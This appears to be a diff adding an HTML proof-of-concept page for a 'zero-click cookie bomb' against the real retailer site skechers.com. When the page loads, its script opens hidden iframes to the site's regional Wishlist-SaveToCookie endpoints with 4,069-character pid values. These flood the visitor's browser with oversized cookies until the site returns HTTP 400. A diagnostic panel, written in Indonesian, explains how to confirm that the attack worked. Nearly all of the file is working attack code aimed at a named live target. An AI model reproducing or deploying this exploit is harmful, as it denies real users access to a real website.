@@ -1,0 +1,72 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>PoC debug</title>
+  <link rel="preconnect" href="https://www.skechers.com">
+</head>
+<body style="font-family:monospace;padding:16px;font-size:14px;line-height:1.5">
+<div id="log">zero-click cookie bomb — DIAGNOSTIC MODE
+</div>
+<div id="panel" style="margin-top:14px;display:none">
+  <p><b>Langkah diagnosa:</b> klik tombol di bawah (membuka tab baru ke halaman search Skechers).</p>
+  <ul>
+    <li>Jika tab baru menampilkan <b>HTTP 400</b> → cookie bomb berhasil.</li>
+    <li>Jika tab baru menampilkan halaman search normal (200) → cookie belum melewati limit (biasanya third-party cookies diblokir, ekstensi pemblokir, atau profile bukan fresh).</li>
+  </ul>
+  <button id="btn" style="padding:10px 16px;font-size:14px">Buka https://www.skechers.com/search/?q=shoes (tab baru)</button>
+  <p id="devhelp" style="color:#555">Cek juga DevTools → Application → Cookies → https://www.skechers.com: seharusnya ada 79 cookie (±22.372 byte; tiga wishlist_product_* @4.069, cc-at_*, id_token_*, banyak dwac_*).</p>
+</div>
+<script>
+(function () {
+  var wl = [
+    'https://www.skechers.com/on/demandware.store/Sites-USSkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'a'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-CASkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'b'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-JPSkechers-Site/en_US/Wishlist-SaveToCookie?pid=' + 'd'.repeat(4069),
+    'https://www.skechers.com/on/demandware.store/Sites-UKSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-DESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-FRSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ITSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ESSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-NLSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-BESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-ATSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-CHSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PLSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-CZSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-HUSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PTSkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-IESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x',
+    'https://www.skechers.com/on/demandware.store/Sites-PESkechers-Site/en_US/Wishlist-SaveToCookie?pid=x'
+  ];
+  var loaded = 0, errors = 0, t0 = Date.now(), shown = false;
+  var logEl = document.getElementById('log');
+  function log(s) { logEl.textContent += '[' + ((Date.now() - t0) / 1000).toFixed(2) + 's] ' + s + '\n'; }
+  function showPanel() {
+    if (shown) return; shown = true;
+    log('SELESAI: ' + loaded + '/' + wl.length + ' iframe selesai, errors=' + errors + ', elapsed=' + ((Date.now() - t0) / 1000).toFixed(2) + 's');
+    document.getElementById('panel').style.display = 'block';
+    document.getElementById('btn').onclick = function () {
+      window.open('https://www.skechers.com/search/?q=shoes', '_blank');
+    };
+  }
+  function done(ok) {
+    loaded++;
+    if (!ok) errors++;
+    log('iframe ' + (ok ? 'load' : 'error') + ' ' + loaded + '/' + wl.length + ' (errors=' + errors + ')');
+    if (loaded === wl.length) setTimeout(showPanel, 300);
+  }
+  wl.forEach(function (url) {
+    var f = document.createElement('iframe');
+    f.style.display = 'none';
+    f.referrerPolicy = 'no-referrer';
+    f.onload = function () { done(true); };
+    f.onerror = function () { done(false); };
+    f.src = url;
+    document.body.appendChild(f);
+  });
+  setTimeout(function () { if (loaded < wl.length) { log('fallback 5s: baru ' + loaded + '/' + wl.length + ' iframe selesai'); showPanel(); } }, 5000);
+})();
+</script>
+</body>
+</html>
